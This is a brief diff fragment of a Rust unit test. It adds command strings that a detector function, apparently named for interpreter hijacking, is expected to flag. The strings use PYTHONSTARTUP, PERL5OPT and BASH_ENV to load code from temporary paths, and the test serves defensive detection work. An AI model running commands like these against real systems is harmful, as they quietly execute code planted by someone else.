+            "PYTHONSTARTUP=/private/tmp/x.py python3",
+            "PERL5OPT='-I/dev/shm/x -Mx' perl app.pl",
+            "BASH_ENV=/tmp/x bash -c ls",
+        ] {
+            assert!(hijack(command), "{command}");
+        }
     }
 
     #[test]
